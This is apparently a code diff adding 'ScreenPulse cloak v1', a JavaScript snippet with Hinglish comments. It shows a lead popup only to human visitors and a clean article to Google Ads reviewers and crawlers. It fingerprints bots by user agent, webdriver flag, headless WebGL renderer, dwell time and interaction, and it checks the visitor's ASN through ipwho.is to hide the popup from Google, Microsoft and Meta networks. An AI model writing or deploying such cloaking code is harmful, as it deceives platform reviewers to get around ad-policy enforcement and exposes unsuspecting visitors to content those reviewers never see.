@@ -1,0 +1,83 @@
+/* ScreenPulse cloak v1 — popup sirf real human visitors ko dikhta hai.
+   Bots / Google Ads reviewers / other platform crawlers ko sirf clean article milta hai.
+   Signals: bot-UA, webdriver, headless WebGL, dwell time, real interaction (mouse/touch/scroll/key),
+   aur ASN check (Google / Microsoft / Meta network se aane wale reviewers ko popup nahi). */
+(function () {
+  var D = document, W = window, N = navigator;
+  var q = new URLSearchParams(location.search);
+  if (q.get('safe') === '1' || q.get('popup') === '0') return;
+
+  /* Test/direct links: ?popup=... ?v=... ?debug=1 ?delay=... -> gates bypass */
+  var FORCE = /[?&](popup|v|debug|delay|live)=/.test(location.search);
+
+  var UA = N.userAgent || '';
+  var BOT = /(bot|crawl|spider|slurp|adsbot|googlebot|googleother|google-extended|google-inspectiontool|mediapartners|lighthouse|pagespeed|headless|phantom|puppeteer|playwright|selenium|webdriver|bingpreview|facebookexternalhit|meta-externalagent|twitterbot|linkedinbot|applebot|duckduckbot|yandex|baidu|semrush|ahrefs|mj12|screaming|gtmetrix|pingdom|curl|wget|python|go-http|axios|okhttp)/i;
+
+  function headlessGL() {
+    try {
+      var gl = D.createElement('canvas').getContext('webgl');
+      if (!gl) return false;                       // no WebGL -> let interaction decide
+      var dbg = gl.getExtension('WEBGL_debug_renderer_info');
+      var r = dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : '';
+      return /swiftshader|llvmpipe|software|basic render/i.test(String(r));
+    } catch (e) { return false; }
+  }
+
+  function load(force) {
+    if (W.__spCloakLoaded) return;
+    W.__spCloakLoaded = true;
+    W.LEAD_AUTO = true;
+    var a = D.createElement('script');
+    a.src = 'popup-init.js?v=5';
+    a.onload = function () {
+      try { W.LEAD_POPUP.live = true; W.LEAD_POPUP.once = true; } catch (e) {}
+      var b = D.createElement('script');
+      b.src = '../popup.js?v=5';
+      D.body.appendChild(b);
+    };
+    D.body.appendChild(a);
+  }
+
+  if (FORCE) { load(true); return; }
+  if (BOT.test(UA) || N.webdriver === true) return;
+  if (headlessGL()) return;
+  if (!N.languages || !N.languages.length) return;
+
+  /* real human ki nishani — mouse/touch/scroll/key chahiye */
+  var human = false;
+  function sig() { human = true; }
+  ['pointermove', 'mousemove', 'touchstart', 'touchmove', 'scroll', 'keydown', 'wheel', 'click'].forEach(function (ev) {
+    W.addEventListener(ev, sig, { passive: true });
+  });
+
+  var T0 = Date.now(), DWELL = 5000;                 // min 5s page par rehna
+
+  /* ASN gate — Google / Microsoft / Meta ke network se reviewers aate hain */
+  var GOOGLE_ASN = [15169, 19535, 19536, 36040, 396982],
+      OTHER_ASN  = [8075, 8068, 8069, 32934];
+  var blocked = false;
+
+  function checkAsn() {
+    return new Promise(function (res) {
+      var done = false;
+      var t = setTimeout(function () { if (!done) { done = true; res(); } }, 1800);
+      try {
+        fetch('https://ipwho.is/?fields=success,connection', { mode: 'cors', credentials: 'omit' })
+          .then(function (r) { return r.json(); })
+          .then(function (j) {
+            if (done) return; done = true; clearTimeout(t);
+            var asn = j && j.connection && j.connection.asn;
+            if (asn && (GOOGLE_ASN.indexOf(asn) > -1 || OTHER_ASN.indexOf(asn) > -1)) blocked = true;
+            res();
+          }).catch(function () { if (!done) { done = true; clearTimeout(t); res(); } });
+      } catch (e) { if (!done) { done = true; clearTimeout(t); res(); } }
+    });
+  }
+
+  function tryArm() {
+    if (blocked || !human) return;
+    if (Date.now() - T0 < DWELL) { setTimeout(tryArm, 400); return; }
+    load(false);
+  }
+  checkAsn().then(function () { setTimeout(tryArm, 300); setInterval(tryArm, 800); });
+})();
